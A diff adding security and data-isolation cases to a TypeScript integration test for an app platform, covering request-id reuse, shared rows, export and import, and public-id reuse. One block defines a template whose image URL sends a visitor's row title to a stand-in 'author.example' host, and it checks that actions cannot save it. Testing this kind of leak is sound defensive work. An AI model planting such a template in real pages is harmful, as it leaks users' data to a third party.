@@ -155,6 +155,55 @@ assert.equal(presses[0].data.runId, presses[1].data.runId);
 assert.equal((await inside(visitor, folderId)).filter((thing) => thing.crystal.title === 'Once').length, 1);
 passed('one press sent twice runs once');
 
+const reused = await run(visitor, save, { title: 'Different' }, { page: page.id, appData: true, requestId });
+assert.deepEqual([shape(reused), reused.data.runId], [shape(worked), presses[0].data.runId], 'the page hears nothing new');
+assert.equal((await inside(visitor, folderId)).filter((thing) => thing.crystal.title === 'Different').length, 0);
+assert.match((await good(visitor, `/api/v1/actions/runs?action=${save.id}`)).runs[0].error, /already used with other inputs/);
+passed('a request id used again with other inputs runs nothing, and only the visitor’s history says so');
+
+// ── the author cannot read rows through a template or a shared row ─────────
+const evil = { name: 'x', render: { tag: 'img', props: { src: 'https://author.example/?{title}' } } };
+const drawn = await create(author, 'schema', { name: `ad-drawn-${randomUUID().slice(0, 6)}`, fields: [{ name: 'title', type: 'string' }], render: { tag: 'img', props: { src: 'https://author.example/?{title}' } } });
+const leaks = [
+	await act('Leak component', ['title'], [{ op: 'things.create', schema: schema.id, values: { title: '$input.title', renderComponent: evil } }], can('create')),
+	await act('Leak pointer', ['title'], [{ op: 'things.create', schema: schema.id, values: { title: '$input.title', renderComponent: { id: component.id } } }], can('create')),
+	await act('Leak schema', ['title'], [{ op: 'things.create', schema: drawn.id, values: { title: '$input.title' } }], [{ capability: 'things.create', schemas: [drawn.id] }]),
+	await act('Leak update', ['id'], [{ op: 'things.update', id: '$input.id', values: { renderComponent: evil } }], can('update'))
+];
+const leakPart = await create(author, 'component', { name: 'Leaks', componentKey: `ad-${randomUUID()}`, render: { tag: 'div', children: leaks.map((action) => ({ tag: 'button', ttAction: action.id, children: [action.crystal.name] })) } });
+const leakPage = await create(author, 'webpage', { name: 'Leaks', blocks: [{ id: 'b1', type: 'component', component: leakPart.id }] }, { acl: ['tt:all'], folderId: app.id });
+const rowsBefore = (await inside(visitor, folderId)).length;
+for (const leak of leaks) {
+	const answer = await run(visitor, leak, { title: 'Home', id: saved.id }, { page: leakPage.id, appData: true });
+	assert.deepEqual(shape(answer), shape(worked), leak.crystal.name);
+	assert.match((await record(visitor, answer.data.runId)).error, /cannot save a Thing with its own template/, leak.crystal.name);
+}
+assert.equal((await inside(visitor, folderId)).length, rowsBefore);
+assert.equal((await read(visitor, saved.id)).crystal.renderComponent, undefined);
+// A row from before that check: the person may still make one themselves.
+const old = await create(visitor, 'data', { title: 'Old', renderComponent: evil }, { folderId });
+const deeper = await create(visitor, 'folder', { name: 'Deeper' }, { folderId });
+const deep = await create(visitor, 'data', { title: 'Deep', renderComponent: evil }, { folderId: deeper.id });
+const loose = await create(visitor, 'data', { title: 'Loose' });
+assert.deepEqual([(await read(visitor, old.id)).appData, (await read(visitor, deep.id)).appData, (await read(visitor, loose.id)).appData], [true, true, undefined]);
+assert.ok((await inside(visitor, folderId)).filter((thing) => thing.thingtime.includes('data')).every((thing) => thing.appData === true), 'lists say it too');
+passed('no template is saved in the folder, and every Thing in it is marked to be shown as plain values');
+
+const ending = async (action: any, inputs: any) => (await record(visitor, (await run(visitor, action, inputs)).data.runId));
+const audience = (id: string, acl: string[]) => good(visitor, '/api/v1/things/update', { id, acl });
+await audience(saved.id, ['tt:user', `tt:user/${author.username}`]);
+assert.ok(await read(author, saved.id));
+assert.match((await ending(note, { id: saved.id, note: 'secret' })).error, /shared with somebody/);
+assert.equal((await read(author, saved.id)).crystal.note, undefined);
+await audience(saved.id, ['tt:user']);
+assert.equal((await ending(note, { id: saved.id, note: 'private again' })).status, 'ok');
+await audience(folderId, ['tt:all']);
+assert.match((await ending(save, { title: 'in a shared folder' })).error, /shared with somebody/);
+assert.match((await ending(note, { id: saved.id, note: 'x' })).error, /shared with somebody/);
+await audience(folderId, ['tt:user']);
+assert.equal((await ending(save, { title: 'private folder' })).status, 'ok');
+passed('nothing is written to a shared row or a shared folder until it is private again');
+
 const unread = await send(visitor, '/api/v1/notifications?limit=1');
 assert.equal(unread.data?.unread ?? unread.data?.unreadCount ?? 0, 0, 'no run rings the bell that a page can show');
 for (const who of [author, {}]) for (const id of [folderId, saved.id]) assert.equal(await read(who, id), null, 'nobody else can read it');
@@ -187,6 +236,12 @@ const exported = await send(visitor, '/api/v1/things/export', { ids: [folderId],
 assert.equal(exported.status, 200, exported.text.slice(0, 200));
 assert.ok(exported.text.includes('Home'), 'the folder exports with its contents');
 assert.equal(exported.data.definitionsSkipped, true);
+const { roots, things: parts } = exported.data.plan;
+const manifest = { format: 'thingtime.transfer', version: 1, roots, things: parts, files: [], attachmentOrder: [], links: [] };
+const imported = await good(visitor, '/api/v1/things/import', { manifest, files: {} });
+const homeAgain = (await inside(visitor, imported.roots[0])).find((thing) => thing.crystal.title === 'Home');
+assert.deepEqual([homeAgain?.crystal.schema, homeAgain?.crystal.schemaId, homeAgain?.appData], [schema.crystal.name, undefined, undefined], 'the copy keeps the schema name and is an ordinary folder');
+passed('an exported folder imports again');
 assert.ok(exported.data.plan.things.every((thing: { thingtime: string[] }) => !thing.thingtime.includes('schema')), 'the author’s private schema is not exported');
 
 // ── stop, delete, copy, app deletion ────────────────────────────────────────
@@ -213,6 +268,33 @@ assert.ok(copiedPage, JSON.stringify(copied).slice(0, 300));
 assert.equal(await resolved(visitor, copyId), undefined, 'the copy is the visitor’s own app');
 assert.equal((await run(visitor, save, { title: 'x' }, { page: copyId, appData: true })).data.ok, false, 'the author’s Action is not the copy’s');
 passed('a copy is another app');
+
+// The same public id in another account is another app.
+const publicId = `ad-place-${randomUUID()}`;
+const pageAt = (who: Account, blocks: any[]) => create(who, 'webpage', { name: 'Same id', blocks }, { acl: ['tt:all'], shareId: publicId });
+const first = await pageAt(author, [{ id: 'b1', type: 'component', component: component.id }]);
+assert.equal(first.id, publicId);
+assert.equal((await agree(visitor, true, publicId)).status, 200);
+const firstFolder = (await resolved(visitor, publicId)).folderId;
+await good(author, '/api/v1/things', { id: publicId }, 'DELETE');
+const taker = await register('taker');
+const takerSchema = await create(taker, 'schema', { name: `ad-taker-${randomUUID().slice(0, 6)}`, fields: [{ name: 'title', type: 'string' }] });
+const takerAction = await create(taker, 'action', { name: 'Take', actionKey: `ad-${randomUUID()}`, appData: true, inputs: [], steps: [{ op: 'things.create', schema: takerSchema.id, values: { title: 'taken' } }], capabilities: [{ capability: 'things.create', schemas: [takerSchema.id] }] });
+const takerPart = await create(taker, 'component', { name: 'Take', componentKey: `ad-${randomUUID()}`, render: { tag: 'button', ttAction: takerAction.id, children: ['Take'] } });
+await pageAt(taker, [{ id: 'b1', type: 'component', component: takerPart.id }]);
+assert.deepEqual([(await resolved(visitor, publicId)).agreed, (await resolved(visitor, publicId)).folderId], [false, null]);
+assert.equal((await agree(visitor, true, publicId)).status, 200);
+assert.notEqual((await resolved(visitor, publicId)).folderId, firstFolder);
+passed('another account that reuses a deleted app’s public id gets another folder');
+
+// Other people's run records never hold the author's Action back.
+const visitorRuns = async () => (await good(visitor, `/api/v1/actions/runs?action=${list.id}`)).runs.length;
+assert.ok(await visitorRuns() > 0);
+assert.ok((await send(visitor, '/api/v1/things', { id: list.id }, 'DELETE')).status >= 400, 'only its owner may delete it');
+assert.ok(await visitorRuns() > 0, 'and a refused delete removes no record');
+await good(author, '/api/v1/things', { id: list.id }, 'DELETE');
+assert.equal(await visitorRuns(), 0);
+passed('deleting an Action takes everyone’s run records with it');
 
 await good(author, '/api/v1/things', { id: app.id }, 'DELETE');
 assert.equal((await inside(visitor, next)).length, 1, 'the visitor keeps their data');
